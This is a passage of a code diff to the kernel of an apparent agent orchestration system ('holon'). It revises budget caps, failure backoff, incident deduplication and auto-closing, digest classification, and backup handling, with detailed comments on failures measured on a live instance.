+        # had EVER produced -- it reported "22 of 12 results delivered" for a department that
+        # had delivered 2 in the day. `EXISTS` asks the question per run and answers once, and
+        # the window is stated on every count, so the number means what the name says.
+        running, today, results = self.wconn.execute(
+            "SELECT sum(r.status='running'), sum(r.started_at>?), "
+            "sum(CASE WHEN r.started_at>? AND EXISTS (SELECT 1 FROM outputs o WHERE o.run_id=r.id) "
+            "THEN 1 ELSE 0 END) "
+            "FROM runs r JOIN tasks t ON t.id=r.task_id "
+            "WHERE t.dept_id=?", (since, since, dept_id)).fetchone()
+        return {"running": running or 0, "runs_last_24h": today or 0, "results_last_24h": results or 0}
+
+    def _claimable_for(self, employee_id: str, stage: str | None, backed: set) -> bool:
+        """Does this body have a READY task in its stage that is not backing off?
+
+        The wake is asking the body to wake up. If the only thing waiting for it is a task
+        whose runs keep failing, the body wakes, finds the same broken thing, and spends its
+        lease again — which is what the backoff exists to prevent. The query mirrors the
+        claim's own conditions (stage, not the kernel's script lane) so the wake and the claim
+        agree on what is claimable.
+        """
+        # `stage` IS ONE STAGE, A STRING -- not a list of stages. Iterating it yielded its
+        # CHARACTERS, so the query asked for stages IN ('r','e','s','e','a','r','c','h') and
+        # found none: the guard meant to stop pointless wakes stopped EVERY wake, and the
+        # instance dispatched nothing at all while every other guard read green.
+        #
+        # Measured live 2026-11-12, twice in one change: first the alias was missing
+        # (`t.lane` with no `t`), and then this. Both failures were SILENT -- the dispatch
+        # died, the schedule stayed live, the clock kept ticking, and the only evidence was a
+        # line in a log nobody reads. That is the finding this audit is about.
+        stages = [stage] if stage else [s for s in (self.org.employee(employee_id).get("stages") or ()) if s]
+        if not stages:
+            return False
+        # The table is ALIASED, because the query names `t.lane` and an unaliased `FROM tasks`
+        # has no `t`. Measured 2026-11-12: this shipped without the alias, so every wake
+        # dispatch died with `OperationalError: no such column: t.lane` — 244 times in the
+        # dispatch log, and the symptom the operator saw was NOTHING: the clock still ticked,
+        # the schedule still read as live, and the only evidence was a line in a log nobody
+        # reads. The instance was silently dead for an hour with every guard green.
+        rows = self.wconn.execute(
+            "SELECT t.id FROM tasks t WHERE t.status='ready' AND t.stage IN ("
+            + ",".join("?" * len(stages)) + ") "
+            "AND NOT (t.lane='script' AND t.stage='execute')", stages).fetchall()
+        return any(r[0] not in backed for r in rows)
 
     def backed_off(self) -> list[str]:
         """Stages whose runs keep failing wait before the next try: 10 min after reaching the incident
@@ -2379,9 +3814,15 @@ class Kernel:
         every wake fixes nothing; the incident does."""
         n0 = int(self.config["healing"]["run_failures_for_incident"])
         out = []
+        # The unit is the JOB, not the stage. A stage that runs and fails is retried as a NEW stage
+        # (`_retry_or_fail`), so counting per stage put every failure in a bucket of one and the
+        # back-off never engaged — and with `max_attempts` at 2 and the threshold at 3, the
+        # INCIDENT never opened either. A command that fails every night ended its work `failed`
+        # and told nobody. Grouped by the work and the stage: the same job, the same stage, failing.
         for r in self.wconn.execute(
-                "SELECT r.task_id, count(*) AS n, max(r.ended_at) AS last FROM runs r JOIN tasks t ON t.id=r.task_id "
-                "WHERE r.status='failed' AND t.status='ready' GROUP BY r.task_id HAVING n>=?", (n0,)).fetchall():
+                "SELECT max(r.task_id) AS task_id, count(*) AS n, max(r.ended_at) AS last FROM runs r "
+                "JOIN tasks t ON t.id=r.task_id WHERE r.status='failed' AND t.status='ready' "
+                "GROUP BY t.parent_id, t.stage HAVING n>=?", (n0,)).fetchall():
             wait = min(timedelta(minutes=10) * 2 ** (r["n"] - n0), timedelta(days=1))
             if r["last"] and datetime.strptime(r["last"], "%Y-%m-%dT%H:%M:%S.%fZ").replace(tzinfo=timezone.utc) \
                     + wait > datetime.now(timezone.utc):
@@ -2389,15 +3830,52 @@ class Kernel:
         return out
 
     def over_budget(self) -> list[str]:
-        """Departments at a cap: their stages wait on the board until the department is under it again."""
+        """Departments at a cap: their stages wait on the board until the department is under it again.
+
+        THREE ceilings, each with its own meaning, because "how much work may this department
+        do in a day" and "how many times may it try" are different questions:
+
+          max_running_per_dept       -- bodies working at once. A cap BELOW the number of bodies
+                                       is not a bound, it is an exclusion: while one body worked,
+                                       the whole department was shut out, and the only symptom
+                                       was the same line a department with no work prints.
+          max_results_per_dept_per_day -- runs that PRODUCED A RESULT. The budget of work.
+          max_runs_per_dept_per_day  -- runs STARTED. The runaway bound.
+
+        A cap of n permits n: a department sitting exactly AT its allowance is not over it. The
+        last run it was allowed is the one that takes it TO the cap, not past it.
+
+        `max_results_per_dept_per_day` falls back to `max_runs_per_dept_per_day` when it is not
+        set, so an instance that declares only the old key behaves exactly as it did.
+
+        **`[budget] results_cap_blocks` (2026-11-16) separates the three by what they are FOR.**
+        Concurrency and attempts are runaway bounds: a department past either is spending without
+        delivering, and blocking it is the whole point. The results ceiling is a different animal --
+        a department sitting AT it has SUCCEEDED, and blocking it there stops work that is going
+        well. Measured on the live instance that motivated this: `executive` had delivered its 12
+        of 12 and had **109 ready stages waiting**, and `community-loo` was at 40 of 12 with 52
+        waiting -- two departments shut out of their own work by their own success. So the results
+        ceiling can be made advisory without touching the other two: `results_cap_blocks = false`
+        leaves the ceiling in place as a thing to REPORT and takes it out of this set. It defaults
+        to `true`, which is exactly the behaviour every instance had before the key existed, so an
+        instance that declares nothing changes nothing.
+        """
         out = []
         for d in self.org.depts():
             cap = self.budget(d["slug"])
-            if not (cap.get("max_running_per_dept") or cap.get("max_runs_per_dept_per_day")):
+            attempts = cap.get("max_runs_per_dept_per_day") or 0
+            results = cap.get("max_results_per_dept_per_day") or attempts
+            # An ABSENT key means today's behaviour: the results ceiling blocks. A present key is
+            # obeyed, so `false` is expressible -- the same rule the other 0-means-unset dials
+            # follow, and for the same reason: the operator's setting is theirs.
+            blocks = bool(cap.get("results_cap_blocks", True))
+            caps_results = results if blocks else 0
+            if not (cap.get("max_running_per_dept") or attempts or caps_results):
                 continue
             use = self.budget_usage(d["id"])
             if (cap.get("max_running_per_dept") and use["running"] >= cap["max_running_per_dept"]) or \
-                    (cap.get("max_runs_per_dept_per_day") and use["runs_last_24h"] >= cap["max_runs_per_dept_per_day"]):
+                    (caps_results and use["results_last_24h"] >= caps_results) or \
+                    (attempts and use["runs_last_24h"] >= attempts):
                 out.append(d["id"])
         return out
 
@@ -2467,6 +3945,32 @@ class Kernel:
         parts.append(f" (holon plan approve {e['id']})")
         return "".join(parts)
 
+    def _schedule_name(self, sid: str) -> str:
+        """A schedule, called by what it does rather than by its id.
+
+        Measured live 2026-11-13: the digest the Chair received carried 32 incident lines, and
+        12 of them read `incident: schedule sch_01M6NGN9S4GH2B62JQBFQ5BSXH keeps failing`. The
+        subject of the sentence -- the thing the Chair has to go and fix -- was a hash. The
+        schedule has no title column, so the name is built from what it does fire: WHO it wakes
+        and WHEN.
+
+        This is the same rule as `_cadence`'s: the Chair is authorising (or here, debugging) an
+        unattended job, and the two facts that decide the matter are the verb and the clock.
+        """
+        s = self.wconn.execute("SELECT kind, cron, stage, employee_id, template_id FROM schedules "
+                               "WHERE id=?", (sid,)).fetchone()
+        if not s:
+            return f"the schedule {sid}"
+        emp = (self.org.employee(s["employee_id"]).get("name") if s["employee_id"] else None)
+        when = self._cadence(s["cron"]).split(" (")[0] if s["cron"] else "on demand"
+        if s["kind"] == "wake" and emp:
+            who = f"{emp}'s {s['stage'] or ''} wake".replace("  ", " ").strip()
+        elif emp:
+            who = f"{emp}'s {s['stage'] or ''} job".replace("  ", " ").strip()
+        else:
+            who = (s["template_id"] or "the scheduled job").replace("-", " ")
+        return f"{who}, {when}"
+
     def _incident_line(self, e) -> str:
         """An incident, said once and with a subject.
 
@@ -2530,19 +4034,38 @@ class Kernel:
         # braces and nested parens, and a global count would reject the rows that do have an id.
         rows = []
         for line in self.pending_for_chair(since_seq):
+            # **FOUR KINDS, AND EACH ONE PROMISES ONLY WHAT IT CAN DELIVER.**
+            #
+            # Measured live 2026-11-13: the digest carried 36 lines, 32 of them incidents, and
+            # `digest_rows` classified **35 of 36 as `question`**. A channel rendering buttons
+            # from that put a "reply" affordance on every incident in the organisation. An
+            # incident is not a question -- it is something the AOS is telling you it needs
+            # fixed, and the honest button is "open it", not "answer it".
+            #
+            # The kinds, and the verb each carries:
+            #   decision -- a yes/no the Chair owes: `approve?` or `sampled for your review`
+            #   question -- an answer the Chair owes: a question on work, or one from a body
+            #   incident -- the AOS needs a fix: the verb is `task show` (open and read)
+            #   notice  -- nothing owed: the classifier being down, a digest line with no id
             row = {"text": line, "id": None, "kind": "notice", "action": None}
-            # the id character class is case-sensitive on purpose: a message id is
-            # `msg_01M5K…`, and a lowercase-only class silently drops the action from every row
-            # that names a message — the whole point of the structured twin.
             m = re.search(r"\((?:holon )?([a-zA-Z][a-zA-Z ]+?) ([a-zA-Z][a-zA-Z0-9_]{5,})\)$",
                           line.strip())
             if m:
                 row["id"] = m.group(2)
                 row["action"] = " ".join(x for x in (m.group(1).strip(), m.group(2)) if x)
-                row["kind"] = "decision" if line.startswith(("approve?", "sampled")) else "question"
-            elif line.startswith(("approve?", "question on", "failed:", "incident:", "lane breach")) \
-                    or re.match(r"^(question|request) from ", line):
-                row["kind"] = "decision" if line.startswith("approve?") else "question"
+                if line.startswith(("approve?", "sampled")):
+                    row["kind"] = "decision"
+                elif (line.startswith("question on")
+                      or re.match(r"^(question|request) from ", line)):
+                    row["kind"] = "question"
+                else:
+                    row["kind"] = "incident"
+            elif line.startswith("approve?") or line.startswith("sampled"):
+                row["kind"] = "decision"
+            elif line.startswith("question on") or re.match(r"^(question|request) from ", line):
+                row["kind"] = "question"
+            elif line.startswith(("incident:", "lane breach")):
+                row["kind"] = "incident"
             rows.append(row)
         return rows
 
@@ -2588,8 +4111,17 @@ class Kernel:
         import shlex
         dropped = (self.config.get("notify") or {}).get("dropped_marker")
         try:
-            p = subprocess.run(command.replace("{message}", shlex.quote(message)), shell=True, capture_output=True,
-                               text=True, timeout=60)
+            # THE STRUCTURED TWIN RIDES THE SAME COMMAND. A button needs a stable id and a
+            # verb per row, and the prose could only ever carry a copy of itself -- so
+            # `{digest_json}` is substituted beside `{message}` with the rows
+            # `digest_rows()` builds from the very same lines. Measured live 2026-11-13:
+            # `digest_rows()` had NO production caller and the Chair's Telegram digest was
+            # 36 prose lines with 12 of them naming a schedule by its hash. A renderer that
+            # wants to draw a button reads this; a renderer that only wants text ignores it.
+            p = subprocess.run(command.replace("{message}", shlex.quote(message))
+                               .replace("{digest_json}", shlex.quote(json.dumps(
+                                   self.digest_rows(last), default=str))), shell=True,
+                               capture_output=True, text=True, timeout=60)
             overlap = (p.stderr or "") + (p.stdout or "")
             # exit 0 is the only proof of delivery the contract gives the kernel, but it is not
             # enough on its own: a command that considers "nothing was configured" a successful
@@ -2647,16 +4179,53 @@ class Kernel:
 
     # ── feedback loops (R5): sensors that post work when something needs attention ──
     def triggers(self, swept: list[dict] | None = None) -> list[dict]:
-        out = []
-        out += self._incidents(swept or [])
-        out += self._build_regression()
-        out += self._guard_triggers()
-        out += self._probation_reviews()
-        out += self._department_retros()
-        out += self._doctor()
-        out += self._backup()
-        out += self._playbook_refinements()
-        out += self._objective_reviews()
+        """Every feedback loop, one at a time, each contained (2026-11-15).
+
+        This was a bare chain of eleven calls, and eight of them had no error handling of their own.
+        A raise in any one skipped every actuator after it -- four of them ran AFTER `_doctor`, the
+        backup among them -- and then skipped the schedule firing that follows this call in `tick()`.
+        So a single wrong line in one check stopped the heartbeat entirely: no dispatch, no backup,
+        no gc. Measured 2026-11-14, when exactly that happened and `holon-tick.service` began exiting
+        1 every two minutes: the kernel was down and could not open an incident about itself, and its
+        own summary line still read normal.
+
+        Each loop is contained now. A failure is recorded in the return value -- so the tick's report
+        says how many loops failed, not merely how many fired -- and an incident is opened for it,
+        because a loop that stops running is the one failure no other sensor can see.
+        """
+        out: list[dict] = []
+        failed: list[str] = []
+
+        def run(name: str, fn) -> None:
+            try:
+                got = fn()
+                if got:
+                    out.extend(got)
+            except Exception as e:                      # one loop must not stop the others
+                failed.append(name)
+                out.append({"trigger": name, "error": f"{type(e).__name__}: {e}"})
+                try:
+                    self._incident(f"Incident: the {name} loop failed",
+                                   f"`{name}` raised {type(e).__name__}: {e}\n\nEvery loop after it in "
+                                   f"`triggers()` still ran -- the chain is contained -- but this one did "
+                                   f"nothing this tick. The traceback is in the journal for the "
+                                   f"heartbeat unit.")
+                except Exception as e2:                 # an incident path that fails is not worth dying for
+                    out.append({"trigger": f"{name} (incident)", "error": f"{type(e2).__name__}: {e2}"})
+
+        for name, fn in (("incidents", lambda: self._incidents(swept or [])),
+                         ("failure incidents", self._resolve_failure_incidents),
+                         ("build regression", self._build_regression),
+                         ("guards", self._guard_triggers),
+                         ("invariants", self._invariant_triggers),
+                         ("probation reviews", self._probation_reviews),
+                         ("department retros", self._department_retros),
+                         ("doctor", self._doctor),
+                         ("backup", self._backup),
+                         ("playbook refinements", self._playbook_refinements),
+                         ("objective reviews", self._objective_reviews)):
+            run(name, fn)
+        self._trigger_failures = failed
         return out
 
     # ── the playbook loop: protocols and rubrics improve from their own evidence ──
@@ -2862,14 +4431,78 @@ class Kernel:
             self.wconn.execute("INSERT OR REPLACE INTO settings VALUES ('backup_ts', ?)", (now(),))
         dest = h["backup_to"] or str(self.home.root / "backups")
         try:
+            # THE REPAIR RUNS WHEN THE BACKUP NEEDS IT, not once at apply time.
+            #
+            # Measured 2026-11-12: the isolation apply repaired the harness's state store, and
+            # the next backup read every file. The one after that denied a read again -- on a
+            # file the agent had created SINCE the apply, whose mask was `---` again. The
+            # harness creates its session files 0700, and a chmod 0700 on a file carrying a
+            # POSIX ACL rewrites that ACL's MASK, so every named entry on it reads
+            # `#effective:---` and the operator cannot read it. The default ACL cannot prevent
+            # it: the default governs what the file INHERITS, and the chmod comes after.
+            #
+            # So the repair is repeated, as the agent, immediately before the copy. The
+            # backup is the thing that needs the read, so the backup is the thing that asks.
+            #
+            # **AND IT IS ASKED ONCE.** `backup.backup()` is what asks -- it is the copy, and
+            # the copy is what needs the read -- so this function does not ask again. It used
+            # to, and the repair is not cheap: measured 2026-11-13, `setup_plan` alone is
+            # 0.36 s for 696 ACL commands and 67 agent repairs, and every backup paid it
+            # twice.
             took = [{"backup": backup.backup(self, dest)["path"]}]
             took.extend({"backup_pruned": f"{r['bytes'] / 1048576:.0f} MB in {Path(r['path']).name}"}
                         for r in backup.prune(dest, int(self.config["retention"]["backup_keep"])))
+            # **WHAT THE PRUNE CANNOT SEE IS PART OF THE PRUNE'S ANSWER.** The retention record
+            # said what it removed and nothing about what it never looked at. Measured 2026-11-16:
+            # 583 MB of the live instance's 1.3 GB `backups/` sat in five operator-named
+            # directories the `holon-backup-*` glob does not match, so a clean prune line was
+            # printed while nearly half the disk was unaccounted for. They are deliberate
+            # snapshots and `unmanaged()` never removes them; the record now says they exist and
+            # how large they are, so the operator can decide rather than discover it by disk.
+            _unmanaged = backup.unmanaged(dest)
+            if _unmanaged:
+                took.append({"backup_unmanaged": (
+                    f"{sum(r['bytes'] for r in _unmanaged) / 1048576:.0f} MB in "
+                    f"{len(_unmanaged)} entr"
+                    f"{'y' if len(_unmanaged) == 1 else 'ies'} carried by no retention rule: "
+                    + ", ".join(Path(r["path"]).name for r in _unmanaged))})
             return took
-        except OSError as e:
+        except Exception as e:
+            # NOT JUST `OSError`. `shutil.copytree` raises `shutil.Error` when it cannot copy
+            # some of a tree's files, and `shutil.Error` is not an `OSError` -- so a copy that
+            # died on a dangling symlink escaped this handler entirely: no incident, and (before
+            # the backup learned to record a partial copy) no manifest either. Measured live
+            # 2026-11-12: the daily backup had been incomplete for THIRTEEN days and every guard
+            # read green, because the only copy of the organization was failing silently.
             r = self._incident("Incident: the scheduled backup failed", f"`holon backup` failed: {e}\nFix the "
                                "cause (disk, permissions, `[healing] backup_to`); done when the next backup succeeds.")
             return [r] if r else []
+
+    def _repair_agent_state(self) -> list[str]:
+        """Re-state the agent's OWN ACLs, as the agent, so the operator can read its state.
+
+        Only the owner of a file may set its ACL, so this has to run AS THE AGENT -- which is
+        what the isolation runner is: it runs as the agent by construction, and the kernel
+        (running as the operator) is one of its allowed callers.
+
+        The repair is idempotent and it is cheap: one `setfacl -R -m u:<owner>:rX,m::rwx`
+        per write target, through the runner's socket. It is needed before EVERY backup,
+        because the harness creates files after the last one.
+        """
+        from holon.execution import isolation as iso
+        try:
+            plan = iso.setup_plan(self)
+        except Exception:
+            return []
+        addr = plan.get("runner_addr")
+        if not addr:
+            return []
+        done = []
+        for cmd in plan.get("agent_repairs") or []:
+            res = iso.runner_exec(" ".join(cmd), str(cmd[-1]), addr, timeout_s=900)
+            if not res["exit_code"]:
+                done.append(cmd[-1])
+        return done
 
     def _doctor(self) -> list[dict]:
         """Integrity on the heartbeat: every `doctor_every_min`, run `holon doctor`; each failing check opens
@@ -2894,6 +4527,7 @@ class Kernel:
             if r:
                 out.append(r)
         out.extend(self._resolve_incidents(set(errors)))
+        out.extend(self._waive_unguarded_closes())
         return out
 
     def _resolve_incidents(self, failing: set[str]) -> list[dict]:
@@ -2931,8 +4565,8 @@ class Kernel:
                 # trail cannot tell the kernel closing its own incident from the Chair
                 # reviewing it, and the audit trail is the one place that difference is
                 # evidence rather than inference.
-                self.work._set(row["id"], "done", note=f"doctor reports {check} clean again",
-                               actor="kernel")
+                self.work._finish(self.work.get(row["id"]), "done", f"doctor reports {check} clean again",
+                                  actor="kernel")
                 # K-2 (G3, 2026-10-30): this close is the kernel's own, so it must leave the
                 # board something that re-checks it -- a registered guard, or a recorded
                 # waiver that says why there is none. Without one, doctor's `incident.guard`
@@ -2980,9 +4614,118 @@ class Kernel:
         # what exists.
         return None
 
+    def _waive_unguarded_closes(self) -> list[dict]:
+        """Record the waiver a doctor incident closed by hand never got.
+
+        The close sweep leaves every close it makes either a registered guard or a recorded
+        waiver. An incident a PERSON closed leaves neither, so doctor's `incident.guard` warns
+        on it forever, and the warning names a command the Chair must run by hand — five times,
+        for closes this mechanism had made correctly every other time. Measured live on
+        2026-11-06: five such incidents (`isolation.off`, `isolation.runner`,
+        `isolation.reach`, `isolation.broker`, `schedule.nowake`), all closed on 2026-10-26/27,
+        all still warning.
+
+        The re-check genuinely exists for a doctor incident — the check that just reported
+        clean — which is the same reason the close sweep records a waiver when no
+        `[checks.class]` names one. So the same waiver is recorded here, and only for the
+        population this mechanism opened: an incident the Chair wrote by hand is the Chair's
+        to waive (`holon incident waive`), not the kernel's to wave.
+        """
+        out = []
+        with write_txn(self.wconn):
+            for row in self.wconn.execute(
+                    "SELECT id, title FROM tasks WHERE stage IS NULL AND source='kernel' AND status='done' AND "
+                    "task_class='incident' AND title LIKE 'Incident: doctor reports %'").fetchall():
+                if self.wconn.execute("SELECT 1 FROM guards WHERE work_id=?", (row["id"],)).fetchone():
+                    continue
+                if self.auth._get(f"incident:{row['id']}:waived"):
+                    continue
+                check = row["title"][len("Incident: doctor reports "):]
+                self.auth._put_raw(f"incident:{row['id']}:waived",
+                                   f"the doctor check `{check}` has no `[checks.class]` entry, so no "
+                                   f"command-decidable guard can be registered for it; `holon doctor` itself is "
+                                   f"the re-check, and this incident was closed without one (the waiver is "
+                                   f"recorded by the kernel's own sweep)"[:400])
+                out.append({"incident": row["id"], "title": row["title"], "waived": True})
+        return out
+
+    def incident_key(self, title: str) -> str:
+        """The identity of an incident's CAUSE, for the dedupe check (2026-11-14).
+
+        `_incident_open` compared titles byte for byte, so anything that changed the wording opened
+        a second incident for a cause that already had one. Measured on the live instance: every
+        large cluster was exactly doubled -- 415 `Incident: runs keep failing on X` beside 415
+        `research: Incident: runs keep failing on X` for the same job, 406 beside 406, 124 beside
+        124. A department prefix is a routing label, not a different cause, and so is the kind
+        label `Incident: `. Key on what is left.
+
+        This is the dedupe key only. The stored title is unchanged: it is what the Chair reads, and
+        the prefix is how the board groups an incident under its department.
+        """
+        k = (title or "").strip()
+        # a leading single-token slug ("research: ", "isolation.secrets: ") is a routing label; a
+        # head with a space in it is part of the sentence and stays. The slug comes first, because
+        # the kind label can sit behind it ("research: Incident: runs keep failing on X").
+        head, sep, rest = k.partition(": ")
+        if sep and head and " " not in head:
+            k = rest
+        for label in ("Incident: ",):
+            while k.startswith(label):
+                k = k[len(label):]
+        return " ".join(k.split()).lower()
+
     def _incident_open(self, title: str) -> bool:
-        return bool(self.wconn.execute("SELECT 1 FROM tasks WHERE stage IS NULL AND title=? AND status IN "
-                                       "('blocked','open','waiting','needs_input')", (title,)).fetchone())
+        """One open incident per CAUSE. The key is normalised (`incident_key`): an exact title
+        match let a prefix change double the stream, which the live instance still shows in its
+        history -- 415 incidents under one title and 415 under the same title with `research: `
+        in front."""
+        key = self.incident_key(title)
+        live = ("blocked", "open", "waiting", "needs_input")
+        for row in self.wconn.execute("SELECT title FROM tasks WHERE stage IS NULL AND "
+                                      "task_class='incident' AND status IN (?, ?, ?, ?)", live):
+            if self.incident_key(row["title"]) == key:
+                return True
+        return False
+
+    def _resolve_failure_incidents(self) -> list[dict]:
+        """Close a "runs keep failing on <task>" incident whose task stopped failing.
+
+        The doctor incidents close when their check reports clean (`_resolve_incidents`); a
+        run-failure incident is a different title population and had no such rule, so the live
+        board on 2026-11-06 carried **eight** of them open, three of them naming tasks whose
+        research stage had already finished. An incident a run recovered stays open, nobody
+        reads it, and the next real one arrives beside a pile of closed-but-open ones — the
+        same lie `_resolve_incidents` records, one layer over.
+
+        The rule names its trigger: the incident closes when the stage it names has RECOVERED —
+        its last run did not fail or expire, or the stage itself is finished. A stage that is
+        still failing has a failed run as its latest one and keeps its incident. (The first
+        draft asked instead whether any run had failed SINCE the incident opened, which closed
+        every incident the moment it was opened — the failures that opened it all came before.
+        A rule that closes an incident at birth is not a rule.) It goes through `Work._set`, so
+        the close is hash-chained like every other status change (law 4).
+        """
+        out = []
+        with write_txn(self.wconn):
+            rows = self.wconn.execute(
+                "SELECT id, title, created_at FROM tasks WHERE stage IS NULL AND source='kernel' AND "
+                "task_class='incident' AND title LIKE 'Incident: runs keep%' AND status IN "
+                "('open','blocked','waiting','needs_input')").fetchall()
+            for row in rows:
+                ref = (re.findall(r"runs keep (?:failing|dying) on (\S+)", row["title"]) or [None])[0]
+                if not ref:
+                    continue
+                # The title names the JOB that keeps failing (an older title named the stage;
+                # the stage's parent is the job, so both are read the same way). The job
+                # recovers when its latest live stage's last run is not a failure.
+                job = self._incident_job(ref)
+                recovered = True if job is None else not self._incident_still_failing(job)
+                if not recovered:
+                    continue
+                self.work._finish(self.work.get(row["id"]), "done", "the stage that was failing recovered",
+                                  actor="kernel")
+                out.append({"incident": row["id"], "title": row["title"], "closed": True})
+        return out
 
     def _incident(self, title: str, intent: str) -> dict | None:
         dept = self.config["healing"]["incident_dept"]
@@ -3028,6 +4771,68 @@ class Kernel:
                 out.append(r)
         return out
 
+    def _inside_an_incident(self, task_id: str) -> bool:
+        """Is this stage part of an incident's own research?
+
+        The recursion, measured on the live instance on 2026-11-06: **~70 incident research
+        stages, most of them carrying 10 or 11 failed runs**, and a chain of incidents in which
+        every incident was the previous one's research. A failing stage opens an incident; that
+        incident's research stage fails; it opens another; and the backoff never engages, because
+        the backoff is per TASK and every link in the chain is a NEW task with zero failures.
+        The chain is why 274 bodies went to incident research in six days (2026-10-26..31) on
+        four underlying causes.
+
+        The first incident in the chain is the one to fix. A stage inside an incident is that
+        incident's research, and the second incident is the same cause wearing another title —
+        so it is not opened. The backoff then does its work on the one stage that is failing.
+        """
+        row = self.wconn.execute(
+            "SELECT p.task_class FROM tasks t JOIN tasks p ON p.id=t.parent_id WHERE t.id=?",
+            (task_id,)).fetchone()
+        return bool(row and row["task_class"] == "incident")
+
+    def _incident_job(self, ref: str) -> str | None:
+        """The JOB a task id belongs to: a stage's parent, or the work itself.
+
+        An incident is about a job -- the thing an operator goes and fixes. A retry is a NEW
+        stage, so an incident whose title named a stage opened a NEW incident on every retry,
+        because the title changed and the dedupe never matched: measured live (2026-11-13),
+        **837 incident works from 86 distinct titles**, 222 of them naming the same task, and
+        411 of the organisation's 530 body sessions were spent re-investigating one cause. The
+        title names the job, which does not change.
+        """
+        row = self.wconn.execute("SELECT id, stage, parent_id FROM tasks WHERE id=?", (ref,)).fetchone()
+        if row is None:
+            return None
+        return row["parent_id"] if row["stage"] else row["id"]
+
+    def _incident_still_failing(self, job_id: str) -> bool:
+        """Is the job still failing? Its latest live stage's last SETTLED run is what answers.
+
+        A run that is still `running` is not evidence of anything: it is the next attempt, and the
+        failures that opened the incident are all still on the board. Reading it as "not failing"
+        closed an incident for a job in a failure loop -- measured live (2026-11-13): **406
+        incidents with one title, created about one per heartbeat over 21 hours**, each closed
+        within seconds of opening because the job's latest run was a live one. A rule that closes
+        an incident for a job that is still failing is a rule that reopens it on the next tick.
+
+        A stage that is `done` or `cancelled` cannot fail again and is skipped; a stage that is
+        `failed` means the job gave up on it, so the path is still broken and the incident stays
+        open. A job with no live stage left has recovered.
+        """
+        for s in self.wconn.execute(
+                "SELECT id, status FROM tasks WHERE parent_id=? AND stage IS NOT NULL "
+                "ORDER BY created_at DESC, rowid DESC", (job_id,)).fetchall():
+            if s["status"] in ("done", "cancelled"):
+                continue
+            if s["status"] == "failed":
+                return True
+            last = self.wconn.execute(
+                "SELECT status FROM runs WHERE task_id=? AND status<>'running' "
+                "ORDER BY started_at DESC, rowid DESC LIMIT 1", (s["id"],)).fetchone()
+            return bool(last and last["status"] in ("failed", "timeout"))
+        return False
+
     def _incidents(self, swept: list[dict]) -> list[dict]:
         h = self.config["healing"]
         out = []
@@ -3035,19 +4840,40 @@ class Kernel:
             n = self.wconn.execute("SELECT count(*) FROM runs WHERE task_id=? AND status='timeout'",
                                    (s["task"],)).fetchone()[0]
             if n >= int(h["lease_expiries_for_incident"]):
-                r = self._incident(f"Incident: runs keep dying on {s['task']}",
+                if self._inside_an_incident(s["task"]):
+                    continue
+                job = self._incident_job(s["task"])
+                if not job:
+                    continue
+                r = self._incident(f"Incident: runs keep dying on {job}",
                                    f"{n} runs of the {s['stage']} stage {s['task']} expired their lease (last employee "
                                    f"{s['employee']}). Find why the harness run dies and fix it.")
                 if r:
                     out.append(r)
         # a run that ends without a valid result returns its stage to the board; a stage that keeps failing
         # means a broken harness, model or brief, which retrying alone never fixes
+        # Grouped by the JOB and the stage, for the reason `backed_off` gives: a retry is a new
+        # stage, so per-stage counts never reached the threshold and a broken command was silent.
+        # The stage must still be OPEN, or the job must have given up on it: a stage that fails is
+        # retried as a new stage, so by the time the job exhausts its attempts its stages are
+        # `failed`, not `ready` — and a command that fails every night ended its work `failed` and
+        # told nobody. A job that later SUCCEEDED is not counted: its failed stages are `failed`
+        # but its work is `done`, so the second condition does not hold.
         for r in self.wconn.execute(
-                "SELECT r.task_id, t.stage, count(*) AS n, max(r.employee_id) AS emp FROM runs r JOIN tasks t "
-                "ON t.id=r.task_id WHERE r.status='failed' AND t.status IN ('ready','claimed') GROUP BY r.task_id "
-                "HAVING n>=?", (int(h["run_failures_for_incident"]),)).fetchall():
-            title = f"Incident: runs keep failing on {r['task_id']}"
+                "SELECT w.id AS job_id, max(r.task_id) AS task_id, t.stage, count(*) AS n, max(r.employee_id) AS emp "
+                "FROM runs r JOIN tasks t ON t.id=r.task_id JOIN tasks w ON w.id=t.parent_id WHERE r.status='failed' "
+                "AND (t.status IN ('ready','claimed') OR w.status='failed') GROUP BY t.parent_id, t.stage "
+                "HAVING n >= CASE WHEN w.status='failed' THEN 2 ELSE ? END",
+                (int(h["run_failures_for_incident"]),)).fetchall():
+            # The title names the JOB, not the stage that failed: a retry is a new stage, so a
+            # stage-named title opened a new incident on every attempt and the dedupe never
+            # matched (measured live: 837 incident works from 86 titles, 411 of the instance's
+            # 530 body sessions spent re-investigating one cause). The stage is still named in
+            # the body of the incident, where the operator reads it.
+            title = f"Incident: runs keep failing on {r['job_id']}"
             if self._incident_open(title):
+                continue
+            if self._inside_an_incident(r["task_id"]):
                 continue
             i = self._incident(title, f"{r['n']} runs of the {r['stage']} stage {r['task_id']} ended without a valid "
                                f"result (last employee {r['emp']}). Read their driver.log files under "
@@ -3057,9 +4883,10 @@ class Kernel:
                 out.append(i)
         for sc in self.wconn.execute("SELECT * FROM schedules WHERE enabled=1 AND failure_streak>=?",
                                      (int(h["schedule_failures_for_incident"]),)).fetchall():
-            r = self._incident(f"Incident: schedule {sc['id']} keeps failing",
-                               f"Schedule {sc['id']} ({sc['kind']} for {sc['employee_id']}) failed "
-                               f"{sc['failure_streak']} times in a row. See {self.home.runtime_dir / 'dispatch.log'}.")
+            r = self._incident(f"Incident: {self._schedule_name(sc['id'])} keeps failing",
+                               f"{self._schedule_name(sc['id']).capitalize()} failed "
+                               f"{sc['failure_streak']} times in a row. See "
+                               f"{self.home.runtime_dir / 'dispatch.log'}.")
             if r:
                 out.append(r)
         return out
@@ -3092,25 +4919,78 @@ class Kernel:
         c = self.config["cadence"]
         out = []
         for d in self.org.depts():
-            if not any("retro" in e["stages"] for e in self.org.employees(d["id"])):
-                continue
+            stewards = [e for e in self.org.employees(d["id"]) if "retro" in e["stages"]]
             props = self.work.messages(to_refs=[f"dept:{d['slug']}"], kind="proposal", unacked=True, limit=500)
             props = [m for m in props if m["to_ref"] == f"dept:{d['slug']}"]
             breaches = self._metric_breaches(d["slug"])
+            if not stewards:
+                # The sensor has no actuator in this department. `_metric_breaches` has exactly one
+                # consumer, and this loop skipped every department where no employee performs the
+                # `retro` stage: so a department whose only employee is a maker, or whose steward is
+                # paused, could sit out of bounds forever while every surface read quiet. A breach
+                # with no steward is an INCIDENT -- the path doctor's own findings take -- and the
+                # department's own trail says so, which costs nothing.
+                if breaches:
+                    last = self.wconn.execute(
